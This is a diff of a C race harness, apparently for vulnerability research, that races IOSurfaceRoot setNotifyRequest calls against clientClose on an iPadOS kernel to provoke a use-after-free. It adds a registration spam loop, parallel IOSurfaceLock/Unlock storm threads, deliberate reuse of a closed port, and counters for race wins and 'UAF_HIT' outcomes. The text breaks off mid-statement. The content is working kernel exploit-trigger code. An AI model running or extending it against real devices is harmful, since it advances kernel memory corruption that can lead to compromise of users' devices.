@@ -1,7 +1,9 @@
 /*
- * race_harness.c — IOSurfaceRoot notify/close race harness.
+ * IOSurfaceRoot setNotifyRequest/clientClose research harness.
  *
- * Dispatch forms recovered from the target kernelcache:
+ * Device profile: kernelcache.release.ipad13, iPadOS 27.0.1.
+ *
+ * Verified dispatch forms:
  *   sel13: struct40 output
  *   sel14: two scalar inputs
  *   sel15: two scalar inputs
@@ -11,7 +13,6 @@
  *   sel19: variable-size NUL-terminated input
  *
  * RACE_STUB builds a deterministic userspace model for CI.
- * The normal build uses IOKit and is intended for the matching device build.
  */
 
 #include "race_harness.h"
@@ -52,11 +53,13 @@
 typedef struct __IOSurface *IOSurfaceRef;
 
 extern IOSurfaceRef IOSurfaceCreate(CFDictionaryRef properties);
+
 extern kern_return_t IOSurfaceLock(
     IOSurfaceRef surface,
     uint32_t options,
     uint32_t *seed
 );
+
 extern kern_return_t IOSurfaceUnlock(
     IOSurfaceRef surface,
     uint32_t options,
@@ -69,10 +72,10 @@ extern CFStringRef kIOSurfaceBytesPerRow;
 extern CFStringRef kIOSurfacePixelFormat;
 #endif
 
-/* Some iOS SDK header variants do not expose this declaration. */
+/* Declaration is absent from some iOS SDK header variants. */
 extern uint32_t IOSurfaceGetID(IOSurfaceRef surface);
 
-#endif /* !RH_KERNEL_MODEL */
+#endif
 
 #define RH_STATE_FILE "race_state.txt"
 #define RH_LOG_FILE   "race_log.txt"
@@ -81,18 +84,45 @@ extern uint32_t IOSurfaceGetID(IOSurfaceRef surface);
 #define RH_KERN_OPEN_FAIL (-1)
 #define RH_KERN_UC_FREED  (-1002)
 
+#define RH_MAX_LOCK_THREADS 8
+
 /* ---------------------------------------------------------------------- */
 /* Time and logging                                                       */
 /* ---------------------------------------------------------------------- */
 
 static FILE *g_log;
 static pthread_mutex_t g_log_mtx = PTHREAD_MUTEX_INITIALIZER;
+
 static uint64_t g_iter_cur;
 static uint64_t g_delay_cur;
-static volatile int g_stop_flag;
+
+/*
+ * Protected by g_control_mtx. A plain volatile int is not sufficient
+ * synchronization between the UI thread and worker threads.
+ */
+static pthread_mutex_t g_control_mtx = PTHREAD_MUTEX_INITIALIZER;
+static int g_stop_flag;
 
 static char g_state_path[512];
 static char g_log_path[512];
+
+static int stop_requested(void)
+{
+    int value;
+
+    pthread_mutex_lock(&g_control_mtx);
+    value = g_stop_flag;
+    pthread_mutex_unlock(&g_control_mtx);
+
+    return value;
+}
+
+static void clear_stop_flag(void)
+{
+    pthread_mutex_lock(&g_control_mtx);
+    g_stop_flag = 0;
+    pthread_mutex_unlock(&g_control_mtx);
+}
 
 static uint64_t now_ns(void)
 {
@@ -207,10 +237,14 @@ static int state_save(const rh_state_t *st)
         st->last_win_delay_us
     );
 
+    if (fflush(f) != 0) {
+        fclose(f);
+        return -1;
+    }
+
     if (fclose(f) != 0)
         return -1;
 
-    /* Atomic replacement within the same directory. */
     return rename(tmp, g_state_path);
 }
 
@@ -229,8 +263,8 @@ static int state_load(rh_state_t *st)
     while (fgets(line, sizeof(line), f)) {
         char *nl;
         char *eq;
-        const char *k;
-        const char *v;
+        const char *key;
+        const char *value;
 
         nl = strchr(line, '\n');
         if (nl)
@@ -241,35 +275,35 @@ static int state_load(rh_state_t *st)
             continue;
 
         *eq = '\0';
-        k = line;
-        v = eq + 1;
+        key = line;
+        value = eq + 1;
 
-        if (!strcmp(k, "version"))
-            st->version = atoi(v);
-        else if (!strcmp(k, "phase"))
-            st->phase = atoi(v);
-        else if (!strcmp(k, "delay_us"))
-            st->delay_us = strtoull(v, NULL, 10);
-        else if (!strcmp(k, "delay_min_us"))
-            st->delay_min_us = strtoull(v, NULL, 10);
-        else if (!strcmp(k, "delay_max_us"))
-            st->delay_max_us = strtoull(v, NULL, 10);
-        else if (!strcmp(k, "delay_step_us"))
-            st->delay_step_us = strtoull(v, NULL, 10);
-        else if (!strcmp(k, "iters_done"))
-            st->iters_done = strtoull(v, NULL, 10);
-        else if (!strcmp(k, "iters_total"))
-            st->iters_total = strtoull(v, NULL, 10);
-        else if (!strcmp(k, "wins_p1"))
-            st->wins_p1 = strtoull(v, NULL, 10);
-        else if (!strcmp(k, "wins_p2"))
-            st->wins_p2 = strtoull(v, NULL, 10);
-        else if (!strcmp(k, "uaf_hits"))
-            st->uaf_hits = strtoull(v, NULL, 10);
-        else if (!strcmp(k, "last_win_iter"))
-            st->last_win_iter = strtoull(v, NULL, 10);
-        else if (!strcmp(k, "last_win_delay_us"))
-            st->last_win_delay_us = strtoull(v, NULL, 10);
+        if (!strcmp(key, "version"))
+            st->version = atoi(value);
+        else if (!strcmp(key, "phase"))
+            st->phase = atoi(value);
+        else if (!strcmp(key, "delay_us"))
+            st->delay_us = strtoull(value, NULL, 10);
+        else if (!strcmp(key, "delay_min_us"))
+            st->delay_min_us = strtoull(value, NULL, 10);
+        else if (!strcmp(key, "delay_max_us"))
+            st->delay_max_us = strtoull(value, NULL, 10);
+        else if (!strcmp(key, "delay_step_us"))
+            st->delay_step_us = strtoull(value, NULL, 10);
+        else if (!strcmp(key, "iters_done"))
+            st->iters_done = strtoull(value, NULL, 10);
+        else if (!strcmp(key, "iters_total"))
+            st->iters_total = strtoull(value, NULL, 10);
+        else if (!strcmp(key, "wins_p1"))
+            st->wins_p1 = strtoull(value, NULL, 10);
+        else if (!strcmp(key, "wins_p2"))
+            st->wins_p2 = strtoull(value, NULL, 10);
+        else if (!strcmp(key, "uaf_hits"))
+            st->uaf_hits = strtoull(value, NULL, 10);
+        else if (!strcmp(key, "last_win_iter"))
+            st->last_win_iter = strtoull(value, NULL, 10);
+        else if (!strcmp(key, "last_win_delay_us"))
+            st->last_win_delay_us = strtoull(value, NULL, 10);
     }
 
     fclose(f);
@@ -286,7 +320,7 @@ int rh_reset_state(void)
 }
 
 /* ---------------------------------------------------------------------- */
-/* Deterministic model used by RACE_STUB                                  */
+/* Deterministic model                                                    */
 /* ---------------------------------------------------------------------- */
 
 #if RH_KERNEL_MODEL
@@ -314,31 +348,31 @@ typedef struct {
     node_t nodes[MODEL_MAX_NODES];
     int node_used[MODEL_MAX_NODES];
 
-    model_client_t cl[MODEL_MAX_CLIENTS];
+    model_client_t clients[MODEL_MAX_CLIENTS];
 
-    volatile int close_done;
+    int close_done;
     int queue_at_close;
     int dangling_nodes;
-
-    uint64_t close_window_us;
     int uaf_hit;
 
-    pthread_mutex_t mtx;
+    uint64_t close_window_us;
+
+    pthread_mutex_t mutex;
 } model_t;
 
 static model_t M = {
-    .mtx = PTHREAD_MUTEX_INITIALIZER
+    .mutex = PTHREAD_MUTEX_INITIALIZER
 };
 
 typedef model_client_t *rh_conn_t;
 
 static void model_reset(void)
 {
-    pthread_mutex_lock(&M.mtx);
+    pthread_mutex_lock(&M.mutex);
 
     memset(M.nodes, 0, sizeof(M.nodes));
     memset(M.node_used, 0, sizeof(M.node_used));
-    memset(M.cl, 0, sizeof(M.cl));
+    memset(M.clients, 0, sizeof(M.clients));
 
     M.close_done = 0;
     M.queue_at_close = 0;
@@ -346,26 +380,33 @@ static void model_reset(void)
     M.uaf_hit = 0;
     M.close_window_us = 800;
 
-    pthread_mutex_unlock(&M.mtx);
+    pthread_mutex_unlock(&M.mutex);
 }
 
 static model_client_t *model_new_client(void)
 {
-    model_client_t *result = NULL;
+    model_client_t *result;
     int i;
 
-    pthread_mutex_lock(&M.mtx);
+    result = NULL;
+
+    pthread_mutex_lock(&M.mutex);
 
     for (i = 0; i < MODEL_MAX_CLIENTS; i++) {
-        if (!M.cl[i].used) {
-            memset(&M.cl[i], 0, sizeof(M.cl[i]));
-            M.cl[i].used = 1;
-            result = &M.cl[i];
+        if (!M.clients[i].used) {
+            memset(
+                &M.clients[i],
+                0,
+                sizeof(M.clients[i])
+            );
+
+            M.clients[i].used = 1;
+            result = &M.clients[i];
             break;
         }
     }
 
-    pthread_mutex_unlock(&M.mtx);
+    pthread_mutex_unlock(&M.mutex);
 
     return result;
 }
@@ -385,121 +426,142 @@ static node_t *model_alloc_node(int client_id)
     return NULL;
 }
 
-static int model_set_notify(model_client_t *cl, int hold_alive)
+static int model_set_notify(
+    model_client_t *client,
+    int hold_alive
+)
 {
     node_t *node;
     int i;
 
-    pthread_mutex_lock(&M.mtx);
+    pthread_mutex_lock(&M.mutex);
 
-    if (cl->freed) {
-        pthread_mutex_unlock(&M.mtx);
+    if (client->freed) {
+        pthread_mutex_unlock(&M.mutex);
         return RH_KERN_UC_FREED;
     }
 
-    if (cl->close_started && !M.close_done) {
+    if (client->close_started && !M.close_done) {
         M.queue_at_close = 1;
-        pthread_mutex_unlock(&M.mtx);
+        pthread_mutex_unlock(&M.mutex);
         return RH_KERN_SUCCESS;
     }
 
-    node = model_alloc_node((int)(cl - M.cl));
+    node = model_alloc_node(
+        (int)(client - M.clients)
+    );
+
     if (!node) {
-        pthread_mutex_unlock(&M.mtx);
+        pthread_mutex_unlock(&M.mutex);
         return -1;
     }
 
-    if (cl->closed)
+    if (client->closed)
         M.dangling_nodes++;
 
     for (i = 0; i < MODEL_MAX_NODES; i++) {
-        if (!cl->nodes[i]) {
-            cl->nodes[i] = node;
+        if (!client->nodes[i]) {
+            client->nodes[i] = node;
             break;
         }
     }
 
     if (hold_alive)
-        cl->async_refs++;
+        client->async_refs++;
 
-    pthread_mutex_unlock(&M.mtx);
+    pthread_mutex_unlock(&M.mutex);
 
     return RH_KERN_SUCCESS;
 }
 
-static void model_flush_close_queue(model_client_t *cl)
+static void model_flush_close_queue(
+    model_client_t *client
+)
 {
-    pthread_mutex_lock(&M.mtx);
+    pthread_mutex_lock(&M.mutex);
 
-    if (M.queue_at_close && !cl->freed) {
-        if (model_alloc_node((int)(cl - M.cl)))
+    if (M.queue_at_close && !client->freed) {
+        if (model_alloc_node(
+                (int)(client - M.clients)
+            )) {
             M.dangling_nodes++;
+        }
 
-        cl->async_refs++;
+        client->async_refs++;
         M.queue_at_close = 0;
     }
 
-    pthread_mutex_unlock(&M.mtx);
+    pthread_mutex_unlock(&M.mutex);
 }
 
-static int model_service_close(model_client_t *cl)
+static int model_service_close(
+    model_client_t *client
+)
 {
     int i;
 
-    pthread_mutex_lock(&M.mtx);
+    pthread_mutex_lock(&M.mutex);
 
-    if (!cl->used || cl->closed) {
-        pthread_mutex_unlock(&M.mtx);
+    if (!client->used || client->closed) {
+        pthread_mutex_unlock(&M.mutex);
         return RH_KERN_SUCCESS;
     }
 
-    cl->close_started = 1;
+    client->close_started = 1;
     M.close_done = 0;
 
-    pthread_mutex_unlock(&M.mtx);
+    pthread_mutex_unlock(&M.mutex);
 
     sleep_us(M.close_window_us);
 
-    pthread_mutex_lock(&M.mtx);
+    pthread_mutex_lock(&M.mutex);
 
     for (i = 0; i < MODEL_MAX_NODES; i++) {
-        if (cl->nodes[i]) {
-            int index = (int)(cl->nodes[i] - M.nodes);
+        if (client->nodes[i]) {
+            int index;
+
+            index =
+                (int)(client->nodes[i] - M.nodes);
 
             M.node_used[index] = 0;
-            cl->nodes[i] = NULL;
+            client->nodes[i] = NULL;
         }
     }
 
     M.close_done = 1;
 
-    pthread_mutex_unlock(&M.mtx);
+    pthread_mutex_unlock(&M.mutex);
 
     sleep_us(M.close_window_us / 2 + 1);
 
-    model_flush_close_queue(cl);
-    cl->closed = 1;
+    model_flush_close_queue(client);
+    client->closed = 1;
 
     return RH_KERN_SUCCESS;
 }
 
-static void model_release_wake(model_client_t *cl)
+static void model_release_wake(
+    model_client_t *client
+)
 {
-    pthread_mutex_lock(&M.mtx);
+    pthread_mutex_lock(&M.mutex);
 
-    cl->async_refs = 0;
+    client->async_refs = 0;
 
-    if (cl->closed && cl->used && !cl->freed)
-        cl->freed = 1;
+    if (client->closed &&
+        client->used &&
+        !client->freed) {
+        client->freed = 1;
+    }
 
-    pthread_mutex_unlock(&M.mtx);
+    pthread_mutex_unlock(&M.mutex);
 }
 
 static int model_signal_walk(void)
 {
     int i;
 
-    pthread_mutex_lock(&M.mtx);
+    pthread_mutex_lock(&M.mutex);
 
     for (i = 0; i < MODEL_MAX_NODES; i++) {
         int client_id;
@@ -509,14 +571,14 @@ static int model_signal_walk(void)
 
         client_id = M.nodes[i].client_id;
 
-        if (M.cl[client_id].freed) {
+        if (M.clients[client_id].freed) {
             M.uaf_hit = 1;
-            pthread_mutex_unlock(&M.mtx);
+            pthread_mutex_unlock(&M.mutex);
             return -1;
         }
     }
 
-    pthread_mutex_unlock(&M.mtx);
+    pthread_mutex_unlock(&M.mutex);
 
     return 0;
 }
@@ -532,6 +594,11 @@ static rh_conn_t kern_open(void)
 }
 
 static int kern_set_notify(rh_conn_t conn)
+{
+    return model_set_notify(conn, 1);
+}
+
+static int kern_set_notify_raw(rh_conn_t conn)
 {
     return model_set_notify(conn, 1);
 }
@@ -566,6 +633,16 @@ static int kern_dangling(void)
     return M.dangling_nodes;
 }
 
+static int kern_lock_storm_start(int count)
+{
+    (void)count;
+    return 0;
+}
+
+static void kern_lock_storm_stop(void)
+{
+}
+
 #else
 
 /* ---------------------------------------------------------------------- */
@@ -578,9 +655,8 @@ typedef struct {
     int wake_valid;
 
     /*
-     * Keep the source surface alive until the iteration has finished.
-     * Releasing it immediately after registration could introduce an
-     * unrelated lifetime bug and obscure the clientClose experiment.
+     * Retained until the complete iteration has finished.
+     * This avoids introducing an unrelated surface-lifetime failure.
      */
     IOSurfaceRef notify_surface;
     uint32_t notify_surface_id;
@@ -595,11 +671,13 @@ static IOSurfaceRef rh_make_surface(void)
     CFStringRef keys[4];
     int32_t values[4];
     CFNumberRef numbers[4];
+
     const void *dict_keys[4];
     const void *dict_values[4];
 
     CFDictionaryRef properties;
     IOSurfaceRef surface;
+
     int i;
 
     keys[0] = kIOSurfaceWidth;
@@ -632,7 +710,9 @@ static IOSurfaceRef rh_make_surface(void)
         &kCFTypeDictionaryValueCallBacks
     );
 
-    surface = properties ? IOSurfaceCreate(properties) : NULL;
+    surface = properties
+        ? IOSurfaceCreate(properties)
+        : NULL;
 
     for (i = 0; i < 4; i++) {
         if (numbers[i])
@@ -694,7 +774,7 @@ static rh_conn_t kern_open(void)
         );
     }
 
-    g_conn.wake_valid = (kr == KERN_SUCCESS);
+    g_conn.wake_valid = kr == KERN_SUCCESS;
 
     if (kr != KERN_SUCCESS) {
         rlog("open: wake-port setup rc=0x%x", kr);
@@ -708,10 +788,8 @@ static rh_conn_t kern_open(void)
 
 /*
  * sel16:
- *   scalarInputCount  = 1
- *   structureInputSize = 0
- *   scalarOutputCount = 1
- *   structureOutputSize = 0
+ *   one scalar input, one scalar output,
+ *   no structure input or output.
  */
 static int rh_get_event_key(
     io_connect_t conn,
@@ -722,6 +800,7 @@ static int rh_get_event_key(
     uint64_t input[1];
     uint64_t output[1];
     uint32_t output_count;
+
     kern_return_t kr;
 
     input[0] = surface_id;
@@ -757,16 +836,10 @@ static int rh_get_event_key(
 
 /*
  * sel17:
- *   scalarInputCount = 0
- *   structureInputSize = 24
- *   asyncReferenceCount = 1
- *   scalarOutputCount = 0
- *   structureOutputSize = 0
- *
- * Input layout used by the current analysis:
- *   +0x00 data
- *   +0x08 event key
- *   +0x10 refcon
+ *   zero scalar inputs,
+ *   24-byte structure input,
+ *   one async reference,
+ *   zero scalar/structure outputs.
  */
 static int rh_call_set_notify_raw(
     io_connect_t conn,
@@ -779,6 +852,7 @@ static int rh_call_set_notify_raw(
 {
     uint64_t references[1];
     uint64_t input24[3];
+
     kern_return_t kr;
 
     references[0] = refcon;
@@ -840,6 +914,24 @@ int rh_user_set_notify_override(
     );
 }
 
+/* Tight registration path used by spam mode. */
+static int kern_set_notify_raw(rh_conn_t conn)
+{
+    return rh_user_set_notify_override(
+        (unsigned)(uintptr_t)conn->conn,
+        17,
+        g_conn.notify_event_key,
+        0x41414141ull
+    );
+}
+
+/*
+ * Full preparation path:
+ * create surface -> query key -> async registration.
+ *
+ * A failed sel16 lookup does not prevent sel17 according to the
+ * currently verified register implementation; key zero is retained.
+ */
 static int kern_set_notify(rh_conn_t conn)
 {
     uint64_t key;
@@ -847,10 +939,6 @@ static int kern_set_notify(rh_conn_t conn)
 
     (void)conn;
 
-    /*
-     * Prepare the surface and key once per connection. Both P1 and P2
-     * then use the same retained source object.
-     */
     if (!g_conn.notify_surface) {
         g_conn.notify_surface = rh_make_surface();
 
@@ -867,6 +955,8 @@ static int kern_set_notify(rh_conn_t conn)
             return -1;
         }
 
+        key = 0;
+
         rc = rh_get_event_key(
             g_conn.conn,
             g_conn.notify_surface_id,
@@ -875,12 +965,13 @@ static int kern_set_notify(rh_conn_t conn)
 
         if (rc != RH_KERN_SUCCESS) {
             rlog(
-                "set_notify: sel16 surface=0x%x rc=%d raw=0x%x",
+                "set_notify: sel16 surface=0x%x "
+                "raw=0x%x; continuing with key=0",
                 g_conn.notify_surface_id,
-                rc,
                 (unsigned int)(-rc)
             );
-            return rc;
+
+            key = 0;
         }
 
         g_conn.notify_event_key = key;
@@ -892,12 +983,7 @@ static int kern_set_notify(rh_conn_t conn)
         );
     }
 
-    return rh_user_set_notify_override(
-        (unsigned)(uintptr_t)g_conn.conn,
-        17,
-        g_conn.notify_event_key,
-        0x41414141ull
-    );
+    return kern_set_notify_raw(&g_conn);
 }
 
 static int kern_close(rh_conn_t conn)
@@ -909,8 +995,8 @@ static int kern_close(rh_conn_t conn)
     kr = IOServiceClose(g_conn.conn);
 
     /*
-     * Do not clear g_conn.conn here. The post-close phase deliberately
-     * reuses the userspace port name to test whether it remains usable.
+     * Keep the port name for the deliberate post-close test.
+     * It is deallocated later in kern_release_wake().
      */
     return kr == KERN_SUCCESS
         ? RH_KERN_SUCCESS
@@ -954,10 +1040,6 @@ static void kern_iter_cleanup(rh_conn_t conn)
 {
     (void)conn;
 
-    /*
-     * Release the source surface only after close, post-close testing,
-     * wake-port teardown and the signal-path walk have completed.
-     */
     if (g_conn.notify_surface) {
         CFRelease(g_conn.notify_surface);
         g_conn.notify_surface = NULL;
@@ -1001,7 +1083,166 @@ static int kern_dangling(void)
     return 0;
 }
 
-#endif /* RH_KERNEL_MODEL */
+/* ---------------------------------------------------------------------- */
+/* Real parallel Lock/Unlock storm                                        */
+/* ---------------------------------------------------------------------- */
+
+typedef struct {
+    pthread_mutex_t mutex;
+
+    int run;
+    int active_threads;
+
+    IOSurfaceRef surface;
+
+    uint64_t pairs[RH_MAX_LOCK_THREADS];
+
+    pthread_t threads[RH_MAX_LOCK_THREADS];
+    int thread_used[RH_MAX_LOCK_THREADS];
+} lockstorm_ctx_t;
+
+static lockstorm_ctx_t g_lockstorm;
+
+static void *thread_lockstorm(void *opaque)
+{
+    int index;
+    int running;
+    uint32_t seed;
+
+    index = (int)(intptr_t)opaque;
+    seed = 0;
+
+    for (;;) {
+        pthread_mutex_lock(&g_lockstorm.mutex);
+
+        running =
+            g_lockstorm.run &&
+            !stop_requested();
+
+        pthread_mutex_unlock(&g_lockstorm.mutex);
+
+        if (!running)
+            break;
+
+        IOSurfaceLock(
+            g_lockstorm.surface,
+            0,
+            &seed
+        );
+
+        IOSurfaceUnlock(
+            g_lockstorm.surface,
+            0,
+            &seed
+        );
+
+        /*
+         * Only this worker writes pairs[index].
+         * The main thread reads it after pthread_join().
+         */
+        g_lockstorm.pairs[index]++;
+    }
+
+    return NULL;
+}
+
+static int kern_lock_storm_start(int count)
+{
+    int i;
+    uint64_t total;
+
+    if (count < 1 || count > RH_MAX_LOCK_THREADS)
+        return -1;
+
+    memset(&g_lockstorm, 0, sizeof(g_lockstorm));
+
+    pthread_mutex_init(&g_lockstorm.mutex, NULL);
+
+    g_lockstorm.surface = rh_make_surface();
+    if (!g_lockstorm.surface) {
+        pthread_mutex_destroy(&g_lockstorm.mutex);
+        return -1;
+    }
+
+    pthread_mutex_lock(&g_lockstorm.mutex);
+    g_lockstorm.run = 1;
+    pthread_mutex_unlock(&g_lockstorm.mutex);
+
+    for (i = 0; i < count; i++) {
+        if (pthread_create(
+                &g_lockstorm.threads[i],
+                NULL,
+                thread_lockstorm,
+                (void *)(intptr_t)i
+            ) == 0) {
+            g_lockstorm.thread_used[i] = 1;
+            g_lockstorm.active_threads++;
+        }
+    }
+
+    if (!g_lockstorm.active_threads) {
+        pthread_mutex_lock(&g_lockstorm.mutex);
+        g_lockstorm.run = 0;
+        pthread_mutex_unlock(&g_lockstorm.mutex);
+
+        CFRelease(g_lockstorm.surface);
+        g_lockstorm.surface = NULL;
+
+        pthread_mutex_destroy(&g_lockstorm.mutex);
+        return -1;
+    }
+
+    rlog(
+        "lock-storm started: %d real threads",
+        g_lockstorm.active_threads
+    );
+
+    total = 0;
+    (void)total;
+
+    return 0;
+}
+
+static void kern_lock_storm_stop(void)
+{
+    int i;
+    uint64_t total;
+
+    pthread_mutex_lock(&g_lockstorm.mutex);
+    g_lockstorm.run = 0;
+    pthread_mutex_unlock(&g_lockstorm.mutex);
+
+    for (i = 0; i < RH_MAX_LOCK_THREADS; i++) {
+        if (g_lockstorm.thread_used[i]) {
+            pthread_join(
+                g_lockstorm.threads[i],
+                NULL
+            );
+
+            g_lockstorm.thread_used[i] = 0;
+        }
+    }
+
+    total = 0;
+
+    for (i = 0; i < RH_MAX_LOCK_THREADS; i++)
+        total += g_lockstorm.pairs[i];
+
+    if (g_lockstorm.surface) {
+        CFRelease(g_lockstorm.surface);
+        g_lockstorm.surface = NULL;
+    }
+
+    pthread_mutex_destroy(&g_lockstorm.mutex);
+
+    rlog(
+        "lock-storm stopped: %" PRIu64
+        " Lock/Unlock pairs",
+        total
+    );
+}
+
+#endif
 
 /* ---------------------------------------------------------------------- */
 /* Race engine                                                            */
@@ -1015,63 +1256,125 @@ enum {
     OUT_UAF_HIT    = 1 << 4
 };
 
-static void outcome_names(int mask, char *buf, size_t size)
+static void outcome_names(
+    int mask,
+    char *buffer,
+    size_t size
+)
 {
     size_t length;
 
     if (!size)
         return;
 
-    buf[0] = '\0';
+    buffer[0] = '\0';
 
     if (mask & OUT_NONE)
-        strncat(buf, "none ", size - strlen(buf) - 1);
+        strncat(
+            buffer,
+            "none ",
+            size - strlen(buffer) - 1
+        );
 
     if (mask & OUT_WIN_P1)
         strncat(
-            buf,
+            buffer,
             "WIN_P1_INSERT_AFTER_CLOSE ",
-            size - strlen(buf) - 1
+            size - strlen(buffer) - 1
         );
 
     if (mask & OUT_WIN_P2_RC0)
         strncat(
-            buf,
+            buffer,
             "WIN_P2_RC0_DANGLING ",
-            size - strlen(buf) - 1
+            size - strlen(buffer) - 1
         );
 
     if (mask & OUT_PORT_DEAD)
         strncat(
-            buf,
+            buffer,
             "P2_CALL_FAILED ",
-            size - strlen(buf) - 1
+            size - strlen(buffer) - 1
         );
 
     if (mask & OUT_UAF_HIT)
         strncat(
-            buf,
+            buffer,
             "UAF_HIT_SIGNAL_PATH ",
-            size - strlen(buf) - 1
+            size - strlen(buffer) - 1
         );
 
-    length = strlen(buf);
+    length = strlen(buffer);
 
-    while (length > 0 && buf[length - 1] == ' ')
-        buf[--length] = '\0';
+    while (length > 0 &&
+           buffer[length - 1] == ' ') {
+        buffer[--length] = '\0';
+    }
 }
 
 typedef struct {
     pthread_barrier_t barrier;
+    pthread_mutex_t mutex;
+
     rh_conn_t conn;
 
     uint64_t delay_us;
     int jitter_inserter;
 
-    volatile int close_ret;
-    volatile int set1_ret;
-    volatile int set2_ret;
+    int close_ret;
+    int set1_ret;
+    int set2_ret;
+
+    int spam_run;
+    int close_done;
+
+    uint64_t spam_max;
+    uint64_t post_close_us;
+
+    uint64_t spam_count;
+    uint64_t spam_ok;
+    uint64_t spam_dedup;
+    uint64_t spam_other;
 } iter_ctx_t;
+
+static void ctx_set_close_done(iter_ctx_t *ctx)
+{
+    pthread_mutex_lock(&ctx->mutex);
+    ctx->close_done = 1;
+    pthread_mutex_unlock(&ctx->mutex);
+}
+
+static int ctx_get_close_done(iter_ctx_t *ctx)
+{
+    int value;
+
+    pthread_mutex_lock(&ctx->mutex);
+    value = ctx->close_done;
+    pthread_mutex_unlock(&ctx->mutex);
+
+    return value;
+}
+
+static void ctx_set_spam_run(
+    iter_ctx_t *ctx,
+    int value
+)
+{
+    pthread_mutex_lock(&ctx->mutex);
+    ctx->spam_run = value;
+    pthread_mutex_unlock(&ctx->mutex);
+}
+
+static int ctx_get_spam_run(iter_ctx_t *ctx)
+{
+    int value;
+
+    pthread_mutex_lock(&ctx->mutex);
+    value = ctx->spam_run;
+    pthread_mutex_unlock(&ctx->mutex);
+
+    return value;
+}
 
 static void *thread_closer(void *opaque)
 {
@@ -1087,6 +1390,8 @@ static void *thread_closer(void *opaque)
 
     started = now_ns();
     ctx->close_ret = kern_close(ctx->conn);
+
+    ctx_set_close_done(ctx);
 
     rlog(
         "close done rc=%d in %llu ns",
@@ -1109,8 +1414,43 @@ static void *thread_inserter(void *opaque)
         sleep_us(ctx->delay_us);
 
     ctx->set1_ret = kern_set_notify(ctx->conn);
+    ctx->spam_count = 1;
 
-    rlog("P1 set_notify sent rc=%d", ctx->set1_ret);
+    if (ctx->spam_max != 1) {
+        while (ctx_get_spam_run(ctx) &&
+               !stop_requested() &&
+               (ctx->spam_max == 0 ||
+                ctx->spam_count < ctx->spam_max)) {
+            int rc;
+
+            rc = kern_set_notify_raw(ctx->conn);
+
+            if (rc == RH_KERN_SUCCESS) {
+                ctx->spam_ok++;
+            } else if (
+                rc == -(int)0xE00002C9
+            ) {
+                ctx->spam_dedup++;
+            } else {
+                ctx->spam_other++;
+            }
+
+            ctx->spam_count++;
+        }
+    }
+
+    rlog(
+        "P1 set_notify rc=%d "
+        "calls=%" PRIu64
+        " ok=%" PRIu64
+        " dedup=%" PRIu64
+        " other=%" PRIu64,
+        ctx->set1_ret,
+        ctx->spam_count,
+        ctx->spam_ok,
+        ctx->spam_dedup,
+        ctx->spam_other
+    );
 
     return NULL;
 }
@@ -1122,6 +1462,7 @@ static int run_one_iteration(
 )
 {
     iter_ctx_t ctx;
+
     pthread_t inserter_thread;
     pthread_t closer_thread;
 
@@ -1129,17 +1470,36 @@ static int run_one_iteration(
     int have_closer;
     int want_p1;
     int want_p2;
+    int lockstorm;
 
     memset(&ctx, 0, sizeof(ctx));
 
     inserter_thread = 0;
     closer_thread = 0;
+
     have_inserter = 0;
     have_closer = 0;
+    lockstorm = 0;
+
+    pthread_mutex_init(&ctx.mutex, NULL);
 
     ctx.delay_us = delay_us;
     ctx.jitter_inserter =
         cfg->phase == RH_PHASE_INFLIGHT;
+
+    ctx.spam_max = cfg->reg_spam;
+    ctx.post_close_us = cfg->post_close_us;
+
+#if RH_KERNEL_MODEL
+    if (ctx.spam_max != 1) {
+        rlog(
+            "model: spam disabled; "
+            "using one registration"
+        );
+
+        ctx.spam_max = 1;
+    }
+#endif
 
     want_p1 =
         cfg->phase == RH_PHASE_INFLIGHT ||
@@ -1154,7 +1514,31 @@ static int run_one_iteration(
     ctx.conn = kern_open();
     if (!ctx.conn) {
         rlog("iteration: open failed");
+        pthread_mutex_destroy(&ctx.mutex);
         return -1;
+    }
+
+    /*
+     * For a meaningful post-close test, establish an async
+     * registration before closing. In inflight mode the inserter
+     * performs this registration as part of the race.
+     */
+    if (!want_p1 && want_p2) {
+        ctx.set1_ret = kern_set_notify(ctx.conn);
+
+        rlog(
+            "pre-close async registration rc=%d",
+            ctx.set1_ret
+        );
+
+        if (ctx.set1_ret != RH_KERN_SUCCESS) {
+            kern_release_wake(ctx.conn);
+            kern_iter_cleanup(ctx.conn);
+            pthread_mutex_destroy(&ctx.mutex);
+
+            *out_mask = OUT_PORT_DEAD;
+            return -1;
+        }
     }
 
     if (pthread_barrier_init(
@@ -1164,8 +1548,24 @@ static int run_one_iteration(
         ) != 0) {
         kern_release_wake(ctx.conn);
         kern_iter_cleanup(ctx.conn);
+        pthread_mutex_destroy(&ctx.mutex);
         return -1;
     }
+
+    if (cfg->lock_during > 0) {
+        lockstorm =
+            kern_lock_storm_start(
+                cfg->lock_during
+            ) == 0;
+
+        if (!lockstorm)
+            rlog("lock-storm failed to start");
+    }
+
+    ctx_set_spam_run(
+        &ctx,
+        want_p1 && ctx.spam_max != 1
+    );
 
     *out_mask = 0;
 
@@ -1188,13 +1588,33 @@ static int run_one_iteration(
         have_closer = 1;
     }
 
+    /*
+     * Spam continues through close and for the configured
+     * post-close interval.
+     */
+    if (have_inserter && ctx.spam_max != 1) {
+        while (!ctx_get_close_done(&ctx) &&
+               !stop_requested()) {
+            sleep_us(20);
+        }
+
+        if (ctx.post_close_us > 0 &&
+            !stop_requested()) {
+            sleep_us(ctx.post_close_us);
+        }
+
+        ctx_set_spam_run(&ctx, 0);
+    }
+
     if (have_inserter)
         pthread_join(inserter_thread, NULL);
 
-    if (have_closer)
+    if (have_closer) {
         pthread_join(closer_thread, NULL);
-    else if (!have_inserter)
+    } else if (!have_inserter) {
         kern_close(ctx.conn);
+        ctx_set_close_done(&ctx);
+    }
 
     pthread_barrier_destroy(&ctx.barrier);
 
@@ -1204,6 +1624,10 @@ static int run_one_iteration(
         *out_mask |= OUT_WIN_P1;
     }
 
+    /*
+     * Explicit P2 call. Spam mode may already have exercised the
+     * same window; this call records a separate observable result.
+     */
     if (want_p2) {
         ctx.set2_ret = kern_set_notify(ctx.conn);
 
@@ -1218,10 +1642,37 @@ static int run_one_iteration(
             *out_mask |= OUT_PORT_DEAD;
     }
 
-    if (cfg->hold_ms > 0)
-        sleep_us((uint64_t)cfg->hold_ms * 1000ull);
+    if (cfg->hold_ms > 0) {
+        sleep_us(
+            (uint64_t)cfg->hold_ms * 1000ull
+        );
+    }
 
+    /*
+     * Drop wake/port references before the final signal-path walk.
+     */
     kern_release_wake(ctx.conn);
+
+    if (lockstorm) {
+        uint64_t deadline;
+        uint64_t duration_ms;
+
+        duration_ms =
